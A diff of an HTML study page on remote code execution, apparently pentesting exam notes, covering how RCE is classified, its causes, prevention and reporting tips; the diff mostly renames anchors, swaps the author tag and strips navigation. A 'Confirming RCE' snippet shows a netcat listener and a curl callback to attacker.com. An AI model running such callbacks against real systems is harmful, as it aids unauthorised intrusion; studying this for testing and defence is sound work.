@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:23 -->
+<!-- 2026-08-07 Fri 15:47 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Remote Code Execution</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,11 +868,11 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgde5ec81">How RCE Actually Gets Classified</a></li>
-<li><a href="#org5fd0f58">Causes of RCE</a></li>
-<li><a href="#org4be3dae">Confirming RCE (Practical)</a></li>
-<li><a href="#org28578a8">Prevention and Mitigation</a></li>
-<li><a href="#orgb874985">Tips</a></li>
+<li><a href="#org3935695">How RCE Actually Gets Classified</a></li>
+<li><a href="#org2df3bb7">Causes of RCE</a></li>
+<li><a href="#orgc61feca">Confirming RCE (Practical)</a></li>
+<li><a href="#org00e1ef7">Prevention and Mitigation</a></li>
+<li><a href="#orgbb764eb">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -913,9 +895,9 @@ Related: <a href="20260206T060728--sql-injection__cybersecurity_technique.html">
          <a href="20260614T002700--file-upload-vulnerabilities__cybersecurity_pentesting_technique.html">File Upload Vulnerabilities</a>
          <a href="20260206T060659--incident-response__concept_cybersecurity.html">Incident Response</a>
 </p>
-<div id="outline-container-orgde5ec81" class="outline-2">
-<h2 id="orgde5ec81">How RCE Actually Gets Classified</h2>
-<div class="outline-text-2" id="text-orgde5ec81">
+<div id="outline-container-org3935695" class="outline-2">
+<h2 id="org3935695">How RCE Actually Gets Classified</h2>
+<div class="outline-text-2" id="text-org3935695">
 <p>
 On the exam and in real reporting, "RCE" alone is rarely the
 correct classification — it's the impact, and the finding should
@@ -982,9 +964,9 @@ vulnerable parameter."
 </p>
 </div>
 </div>
-<div id="outline-container-org5fd0f58" class="outline-2">
-<h2 id="org5fd0f58">Causes of RCE</h2>
-<div class="outline-text-2" id="text-org5fd0f58">
+<div id="outline-container-org2df3bb7" class="outline-2">
+<h2 id="org2df3bb7">Causes of RCE</h2>
+<div class="outline-text-2" id="text-org2df3bb7">
 <ul class="org-ul">
 <li><b>Vulnerabilities:</b> Software vulnerabilities, such as buffer
 overflows, <a href="20260206T060728--sql-injection__cybersecurity_technique.html">SQL Injection</a>, or the
@@ -1000,9 +982,9 @@ credential brute force)</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org4be3dae" class="outline-2">
-<h2 id="org4be3dae">Confirming RCE (Practical)</h2>
-<div class="outline-text-2" id="text-org4be3dae">
+<div id="outline-container-orgc61feca" class="outline-2">
+<h2 id="orgc61feca">Confirming RCE (Practical)</h2>
+<div class="outline-text-2" id="text-orgc61feca">
 <p>
 Since RCE is often blind (no direct output returned in the
 response), confirmation typically relies on out-of-band signals
@@ -1010,11 +992,11 @@ rather than visible response content:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a41ede6af6ad4665bf1eff561e2c914f>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5abae19c705d4ca39823d6d5129eaff4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a41ede6af6ad4665bf1eff561e2c914f=document.querySelector('button[name=btn_a41ede6af6ad4665bf1eff561e2c914f]');
-copyBtnbtn_a41ede6af6ad4665bf1eff561e2c914f.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# DNS/HTTP callback — start a listener first\nnc -lvnp 4444\n\n# Payload triggers a connection back, confirming code execution\n# even when the application gives no visible indication of success\ncurl \"http://attacker.com/rce-confirmed\"\n`);copyBtnbtn_a41ede6af6ad4665bf1eff561e2c914f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a41ede6af6ad4665bf1eff561e2c914f.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4=document.querySelector('button[name=btn_5abae19c705d4ca39823d6d5129eaff4]');
+copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# DNS/HTTP callback — start a listener first\nnc -lvnp 4444\n\n# Payload triggers a connection back, confirming code execution\n# even when the application gives no visible indication of success\ncurl \"http://attacker.com/rce-confirmed\"\n`);copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1034,9 +1016,9 @@ alone — it's unambiguous evidence rather than circumstantial.
 </p>
 </div>
 </div>
-<div id="outline-container-org28578a8" class="outline-2">
-<h2 id="org28578a8">Prevention and Mitigation</h2>
-<div class="outline-text-2" id="text-org28578a8">
+<div id="outline-container-org00e1ef7" class="outline-2">
+<h2 id="org00e1ef7">Prevention and Mitigation</h2>
+<div class="outline-text-2" id="text-org00e1ef7">
 <ul class="org-ul">
 <li><b>Patch management:</b> Keep software and systems up-to-date with
 the latest security patches</li>
@@ -1057,9 +1039,9 @@ attacks</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgb874985" class="outline-2">
-<h2 id="orgb874985">Tips</h2>
-<div class="outline-text-2" id="text-orgb874985">
+<div id="outline-container-orgbb764eb" class="outline-2">
+<h2 id="orgbb764eb">Tips</h2>
+<div class="outline-text-2" id="text-orgbb764eb">
 <ul class="org-ul">
 <li>On the exam, never write up a finding as simply "RCE" — always
 name the underlying mechanism from the table above; graders are
@@ -1079,20 +1061,6 @@ Deserialization note</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1100,7 +1068,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
